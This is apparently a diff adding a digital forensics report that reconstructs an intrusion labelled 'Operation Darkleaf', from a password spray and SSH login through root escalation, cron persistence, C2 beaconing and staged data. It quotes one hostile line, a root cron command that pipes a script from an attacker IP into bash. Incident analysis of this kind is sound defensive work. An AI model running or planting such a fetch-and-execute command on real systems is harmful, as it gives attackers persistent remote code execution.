@@ -1,0 +1,20 @@
+OPERATION DARKLEAF — PHASE 4 ATTACK RECONSTRUCTION
+============================================================
+
+[INITIAL ACCESS]
+  Confirmed: External IP 45.77.201.9 authenticated to appserver01 via SSH password as 'backup_svc' at Dec 01 02:41:22 (evidence_auth.log Line #17) immediately after a 10-user password spray (Lines #7-#16).
+
+[CREDENTIAL EXPOSURE OR ABUSE]
+  Confirmed: Plaintext FTP credentials for 'backup_svc' were exposed on the internal network (evidence_network.pcap Packets #29-#32). Probable/Strongly Supported: Password reuse across FTP and SSH is consistent with the compromise, though auth.log does not log passwords.
+
+[PRIVILEGE ESCALATION]
+  Confirmed: 'backup_svc' used sudo to spawn /bin/bash as root (Line #18) and edit root's crontab (Line #19).
+
+[PERSISTENCE]
+  Confirmed: Root cron job executed 'curl -s http://45.77.201.9/gate.php | bash' at Dec 01 02:42:06 (Line #20).
+
+[COMMAND AND CONTROL]
+  Confirmed: Internal host 10.10.0.12 beaconed 15 times (~19.991s interval) to 45.77.201.9:80 via GET /gate.php?id=BL12 with Base64-encoded C2 domain 'update.darkleaf-c2.net' in X-Update (Packets #33-#62).
+
+[DATA STAGING AND EXFILTRATION]
+  Confirmed Staging Note / Unverified Exfiltration: Deleted ?TAGING.TXT recovered from evidence_disk.img lists customers.csv, payroll_2026.xlsx, and vpn_keys.zip targeting 45.77.201.9, but no exfiltration transfer is observed in PCAP or logs.
